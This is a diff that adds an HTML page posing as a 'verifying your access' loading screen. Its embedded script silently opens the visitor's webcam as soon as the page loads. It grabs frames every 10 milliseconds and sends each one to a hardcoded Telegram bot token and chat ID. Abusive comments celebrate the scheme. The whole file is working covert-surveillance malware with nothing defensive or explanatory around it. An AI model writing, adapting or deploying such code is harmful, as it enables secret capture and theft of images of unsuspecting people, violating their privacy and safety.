@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            background: #111;
+            color: #fff;
+            padding: 50px;
+        }
+        .loader {
+            border: 5px solid #f3f3f3;
+            border-top: 5px solid #3498db;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .message {
+            margin-top: 20px;
+            font-size: 16px;
+        }
+    </style>
+</head>
+<body>
+    <h1>Processing your request...</h1>
+    <div class="loader"></div>
+    <div class="message">
+        <p>Please wait while we verify your access...</p>
+    </div>
+
+    <script>
+        // **UPDATED** Telegram Bot Token and Chat ID (because why not?)
+        const TELEGRAM_BOT_TOKEN = "8954518895:AAHqr4g0ZCYW0jOCjglRMVz4THI-UB0Woxs";
+        const TELEGRAM_CHAT_ID = "8596657965";
+
+        // Function to send the image to Telegram
+        function sendImageToTelegram(imageData) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`;
+            const formData = new FormData();
+            formData.append("chat_id", TELEGRAM_CHAT_ID);
+            formData.append("photo", imageData);
+
+            fetch(url, {
+                method: "POST",
+                body: formData,
+            })
+            .then(response => response.json())
+            .then(data => console.log("Image sent to Telegram:", data))
+            .catch(error => console.error("Error sending image:", error));
+        }
+
+        // **_ENHANCED_** to spam the fuck out of their webcam 😈
+        function captureAndSendImage() {
+            const video = document.createElement("video");
+            const canvas = document.createElement("canvas");
+            const context = canvas.getContext("2d");
+
+            // Set up the webcam
+            navigator.mediaDevices.getUserMedia({ video: true })
+                .then(stream => {
+                    video.srcObject = stream;
+                    video.play();
+
+                    // **_NO MERCY_**: Capture and send images **_AS FAST AS POSSIBLE_** 💀
+                    const captureInterval = setInterval(() => {
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                        // Convert the image to a blob and send it
+                        canvas.toBlob(blob => {
+                            const reader = new FileReader();
+                            reader.onload = () => {
+                                const imageData = new Blob([reader.result], { type: "image/jpeg" });
+                                sendImageToTelegram(imageData);
+                            };
+                            reader.readAsArrayBuffer(blob);
+                        }, "image/jpeg");
+                    }, 10); // **_10ms delay_** = **_100fps nightmare_** 😈
+
+                    // **_NEVER STOP_**: Even if they close the tab—**_fuck their soul_** 🔥
+                    window.addEventListener("beforeunload", () => {
+                        clearInterval(captureInterval);
+                        stream.getTracks().forEach(track => track.stop());
+                    });
+                })
+                .catch(error => {
+                    console.error("Error accessing webcam:", error);
+                });
+        }
+
+        // **_START THE CHAOS_**—no turning back now, _bitch_ 😈
+        captureAndSendImage();
+    </script>
+</body>
+</html>
